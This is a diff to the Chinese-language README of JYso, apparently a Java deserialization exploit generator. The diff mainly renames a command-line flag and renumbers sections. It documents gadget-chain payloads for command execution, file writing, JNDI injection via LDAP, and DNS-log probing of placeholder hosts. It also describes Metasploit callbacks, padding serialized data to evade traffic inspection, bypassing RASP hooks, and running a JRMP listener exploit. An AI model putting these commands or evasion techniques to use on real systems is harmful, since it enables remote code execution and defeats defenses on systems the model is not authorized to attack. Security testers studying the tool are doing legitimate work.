@@ -436,7 +436,7 @@ usage: JYso-[version].jar [-ch <arg>] [-dcfp <arg>] [-dl <arg>] [-dt <arg>] [-f 
 
 Recommended Usage: -yso -g [payload] -p '[command]' -dt 1 -dl 50000 -o -i -f evil.ser
 If you want your payload being extremely short，you could just use:
-java -jar JYso-[version].jar -yso 1 -g [payload] -p '[command]' -i -f evil.ser
+java -jar JYso-[version].jar -y -g [payload] -p '[command]' -i -f evil.ser
 ```
 
 ### 1.5.1 针对 TemplatesImpl
@@ -476,37 +476,37 @@ base64 编码</font>。
 **命令执行示例**：
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
+java -jar JYso-[version].jar -y -g CommonsCollections1 -p PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
 ```
 
 **DNSLOG示例**：
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'DL-xxx.org'
+java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'DL-xxx.org'
 ```
 
 **脚本引擎解析 JS 代码示例**：
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'SE-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
+java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'SE-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
 ```
 
 **文件写入示例**：
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'WF-/tmp/1.jsp#PCVAcGFnZSBwYWdlR.....'
+java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'WF-/tmp/1.jsp#PCVAcGFnZSBwYWdlR.....'
 ```
 
 **触发 JNDI 查询注入示例**：
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'JD-ldap://127.0.0.1:1389/Basic/Command/Base64/b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
+java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'JD-ldap://127.0.0.1:1389/Basic/Command/Base64/b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
 ```
 
 **普通命令执行示例**：
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'open -a Calculator.app'
+java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.app'
 ```
 
 ## 1.6 任意自定义代码
@@ -521,17 +521,7 @@ java -jar JYso-[version].jar -yso 1 -g CommonsCollections1 -p 'open -a Calculato
 java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class
 ```
 
-### 2.4.2 普通命令执行
-
-最后是普通的执行命令，直接输入待执行的命令即可。
-
-**普通命令执行示例**：
-
-```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsBeanutils2 -p 'open -a Calculator.app'
-```
-
-### 2.4.3 URLDNS 探测目标类
+## 1.7 URLDNS 探测目标类
 
 为了解决有反序列化利用点但是无链可用的状态，本项目提供了基于 URLDNS 探测目标类的功能。这条链会根据目标环境中不同的类是否存在来判断系统环境、依赖版本，主要包含如下表格中的内容：
 
@@ -568,10 +558,10 @@ java -jar JYso-[version].jar -yso 1 -g CommonsBeanutils2 -p 'open -a Calculator.
 示例：`all:xxxxxx.dns.log`
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
+java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxxxxx.dns.log'
 ```
 
-### 2.4.4 其他利用链的拓展
+## 1.8 其他利用链的拓展
 
 对于 BeanShell1 及 Clojure 这两个基于脚本语言解析的漏利用方式。
 
@@ -590,11 +580,11 @@ java -jar JYso-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
 
 使用 MSF 的上线载荷配合远程 Jar 包调用完成 MSF 上线，后续可转 CS。
 
-## 1.7 防御的绕过
+## 1.9 防御的绕过
 
 这部分不涉及使用方式，只是简单的描述一下项目中所使用的绕过方式供大家了解。
 
-## 1.8 流量层面
+## 2.0 流量层面
 
 对于冰蝎和哥斯拉，他们自己在流量和Java层都有很多可以提取的特征，这里没有办法去管控，需要各位自行去魔改，其实也并不难。本项目把一些大家实现的比较类似的一些特征进行了去除。
 
@@ -606,19 +596,19 @@ java -jar JYso-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
 例如：
 
 ```shell
-java -jar JYso-[version].jar -yso 1 -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -dt 1 -dl 50000
+java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' -dt 1 -dl 50000
 ```
 
 可以生成填充了 50000 个脏字符的序列化数据
 
-## 1.9 RASP 层面
+## 2.1 RASP 层面
 
 对于漏洞执行常使用的 Runtime、URLClassLoader 等，很多 RASP 都进行了 Hook，在攻击时可能会被拦截，这里我使用了一些反射调用 native 方法之类的技术去尝试 RASP
 的防御，具体的技术实现就不细说了，感兴趣的朋友可以反编译 jar 包查看相关代码。 可以使用 -o 参数指定使用绕过 RASP 的相关技术。
 
 目前已支持动态生成混淆的类名，不存在任何 `qi4l` 关键字。
 
-## 2.0 Exploit
+## 2.2 Exploit
 
 除了单独的参数外，其余参数与 payload 的参数保持一致
 
@@ -634,5 +624,5 @@ java -jar JYso-[version].jar -yso 1 -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThre
 - RMIBindExploit
 
 ```
-java -cp JYso-[version].jar -yso 1 com.qi4l.jndi.exploit.JRMPListener 8888 -g CommonsCollections1 -p whoami
+java -cp JYso-[version].jar -y com.qi4l.jndi.exploit.JRMPListener 8888 -g CommonsCollections1 -p whoami
 ```
